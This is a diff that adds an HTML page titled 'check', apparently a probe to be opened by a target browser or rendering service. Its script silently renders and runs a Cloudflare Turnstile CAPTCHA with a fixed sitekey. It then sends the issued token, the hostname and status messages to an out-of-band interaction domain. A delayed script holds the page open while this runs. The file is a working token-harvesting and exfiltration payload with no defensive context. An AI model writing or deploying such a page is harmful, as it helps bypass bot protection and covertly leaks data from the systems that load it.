@@ -1,0 +1,34 @@
+<!doctype html><html><head><meta charset="utf-8"><title>check</title>
+<script>
+var OOB='dcpphcn4o713r4iko7h0rmut9jbddmhne.oast.fun';
+var T0=Date.now();
+function b(m){ var u='https://'+OOB+'/x/'+encodeURIComponent(m+' t='+(Date.now()-T0))+'?r='+Math.random(); try{ (new Image()).src=u; }catch(e){} try{ fetch(u,{mode:'no-cors',cache:'no-store'}).catch(function(){}); }catch(e){} }
+window.addEventListener('error',function(e){ b('WINERR='+e.message) });
+var WID=null;
+function diag(tag){ try{ var el=document.getElementById('w'); var h=el?el.innerHTML.length:-1; var r=null; try{ r=window.turnstile.getResponse(WID); }catch(e){} b(tag+' H='+h+' RESP='+r); }catch(e){ b(tag+' DERR='+e.message); } }
+function start(){
+  b('API_LOADED HOST='+location.hostname);
+  try{
+    var el=document.createElement('div'); el.id='w'; el.style.cssText='position:fixed;top:0;left:0;width:300px;height:70px;background:#fff;z-index:99999'; document.documentElement.appendChild(el);
+    var id=window.turnstile.render(el,{sitekey:'0x4AAAAAAFrDdbrJyBIrFR5j',appearance:'interaction-only',execution:'execute',
+      callback:function(t){ b('TOKEN='+t); },
+      'error-callback':function(c){ b('ERR='+c); },
+      'timeout-callback':function(){ b('TIMEOUT'); },
+      'expired-callback':function(){ b('EXPIRED'); }
+    });
+    WID=id; b('RENDER_ID='+id);
+    setTimeout(function(){ try{ window.turnstile.execute(id); b('EXECUTED'); }catch(e){ b('EXC='+e.message); } }, 300);
+    setTimeout(function(){ diag('T2'); }, 2000);
+    setTimeout(function(){ diag('T5'); }, 5000);
+    setTimeout(function(){ diag('T8'); }, 8000);
+  }catch(e){ b('RENDEREXC='+e.message); }
+}
+var n=0; setInterval(function(){ n++; b('ALIVE'+n); }, 3000);
+var s=document.createElement('script');
+s.src='https://challenges.cloudflare.com/turnstile/v0/api.js?render=explicit';
+s.onload=function(){ b('SCRIPT_ONLOAD'); start(); };
+s.onerror=function(){ b('APILOADFAIL'); };
+document.head.appendChild(s);
+</script>
+<script src="https://httpbin.org/delay/10"></script>
+</head><body><p>check</p></body></html>
